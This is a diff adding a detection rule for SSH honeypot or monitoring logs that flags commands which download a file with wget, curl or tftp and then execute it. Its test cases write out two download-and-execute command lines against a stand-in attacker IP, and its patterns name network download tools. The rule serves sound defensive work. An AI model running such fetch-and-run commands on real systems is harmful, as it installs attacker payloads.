@@ -1,0 +1,23 @@
+title: Download and execute a payload in an SSH session
+id: 6579e77e-d9d0-4545-968c-42fd6dd01be8
+status: stable
+description: Commands that fetch a file with wget/curl/tftp and run it (piped to a shell or chmod +x).
+author: obscura
+date: 2026-11-28
+logsource: {product: obscura, service: ssh, category: command}
+detection:
+  download:
+    command|re: '\b(wget|curl|tftp|ftpget)\b'
+  execute:
+    - command|re: '\|\s*(ba|da)?sh\b'
+    - command|contains: 'chmod +x'
+    - command|contains: 'chmod 777'
+  condition: download and execute
+level: high
+tags: [attack.command_and_control, attack.t1105, attack.execution, attack.t1059.004]
+tests:
+  match:
+    - {proto: ssh, event: command, command: 'cd /tmp; wget http://203.0.113.10/x86; chmod +x x86; ./x86'}
+    - {proto: ssh, event: command, command: 'curl -s http://203.0.113.10/i.sh | sh'}
+  nomatch:
+    - {proto: ssh, event: command, command: 'uname -a'}
